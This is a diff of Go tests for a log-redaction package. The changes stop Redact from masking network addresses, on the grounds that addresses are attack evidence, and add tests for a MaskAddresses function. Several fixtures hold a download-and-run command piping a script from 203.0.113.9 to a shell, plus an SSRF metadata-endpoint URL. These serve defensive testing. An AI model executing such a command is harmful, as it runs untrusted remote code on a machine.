@@ -72,7 +72,7 @@ func TestRedactLeavesNothingOut(t *testing.T) {
 		for _, r := range redactions {
 			s = r.re.ReplaceAllString(s, r.with)
 		}
-		return ipv4RE.ReplaceAllStringFunc(s, Redact)
+		return s
 	}
 	pieces := []string{"0800-0000-1234", "+62 800-0000-123", "62 8", "3201", "0000", "00000000", "a@example.com", "eyJhbGciOi.x", "eyJ", "Bearer abcdefgh1", "basic\tabcdefghij", "bearer ........", "Basic ~~~~====", "pin=123", "otp: 4711",
 		"password\"\n:\u00a0abc", "198.51.100.7", "1.1.1.1", "10.0.0.1", strings.Repeat("a", 32), strings.Repeat("f0", 16), strings.Repeat("x_", 20), "00.000.000.0-000.000", "x", "-", ".", "/", " ", "Z", "9", "=", ":", "@", "\u017f", "produk", "order"}
@@ -116,15 +116,49 @@ func BenchmarkRedact(b *testing.B) {
 }
 
 func TestRedact(t *testing.T) {
-	for _, secret := range []string{"person@example.com", "0000000000000001", "080000001234", "+6280000001234", "0800-0000-1234", "203.0.113.9",
+	for _, secret := range []string{"person@example.com", "0000000000000001", "080000001234", "+6280000001234", "0800-0000-1234",
 		"eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIn0.c2lnbmF0dXJl"} {
 		if got := Redact("a=" + secret + " x"); strings.Contains(got, secret) {
 			t.Errorf("%s was not masked: %s", secret, got)
 		}
 	}
-	// An address the attacker aims at is evidence, not personal data.
-	if got := Redact("http://169.254.169.254/"); !strings.Contains(got, "169.254.169.254") {
-		t.Error("the internal target was masked too")
+}
+
+// A network address is evidence, whoever it belongs to: the server that a payload
+// calls back, the target of an SSRF, the address in a forged header. Whoever
+// follows up an attack has to see it, in the evidence, in the capture and in the
+// text that the AI panel gets.
+func TestRedactKeepsAddresses(t *testing.T) {
+	for _, s := range []string{"curl http://203.0.113.9/x.sh | sh", "http://169.254.169.254/", "from 2001:db8::7 now", "http://[::1]/ and 10.1.2.3 and 172.16.0.9", "::ffff:198.51.100.7", "ip:2001:db8:1:2:3:4:5:6.", "X-Real-Ip: 198.51.100.77"} {
+		if got := Redact(s); got != s {
+			t.Errorf("%q became %q, but an address stays", s, got)
+		}
+	}
+	if got := Evidence("curl http://203.0.113.9/x.sh | sh"); got != "curl http://203.0.113.9/x.sh | sh" {
+		t.Errorf("the evidence lost the address of the server that the payload calls: %q", got)
+	}
+	if got := Redact("a=person@example.com from 203.0.113.9"); strings.Contains(got, "person@") || !strings.Contains(got, "203.0.113.9") {
+		t.Errorf("the e-mail address must go and the address must stay: %q", got)
+	}
+}
+
+// What leaves the machine has no public address. Private, loopback, link-local
+// and metadata addresses are the aim of an attack and stay, and so does text that
+// only looks like an address.
+func TestMaskAddresses(t *testing.T) {
+	for _, s := range []string{"curl http://203.0.113.9/x.sh | sh", "from 2001:db8::7 now", "ip:2001:db8:1:2:3:4:5:6.", "x=[2001:db8::1]:8080", "::ffff:198.51.100.7", "a 2001:db8:: b", "2001:DB8::A", "http://172.32.0.1/"} {
+		if got := MaskAddresses(s); !strings.Contains(got, "[IP]") || strings.Contains(strings.ToLower(got), "db8") || strings.Contains(got, ".9/") || strings.Contains(got, "198.51") || strings.Contains(got, "172.32") {
+			t.Errorf("%q became %q, an address is left", s, got)
+		}
+	}
+	for _, s := range []string{"http://[::1]/", "http://[fd00:ec2::254]/", "fe80::1 is near", "::ffff:169.254.169.254", "10.1.2.3", "172.16.0.9", "172.31.255.1", "192.168.1.1", "127.0.0.1", "100.100.100.200", "0.0.0.0",
+		"at 12:30:45.123", "mac de:ad:be:ef:00:11", "std::string and a::b::c", "::", "see 12:30: done", "no address in this text"} {
+		if got := MaskAddresses(s); got != s {
+			t.Errorf("%q became %q, but nothing in it is an address that reveals somebody", s, got)
+		}
+	}
+	if got := MaskAddresses("curl http://203.0.113.9/x.sh | sh"); got != "curl http://[IP]/x.sh | sh" {
+		t.Errorf("%q", got)
 	}
 }
 
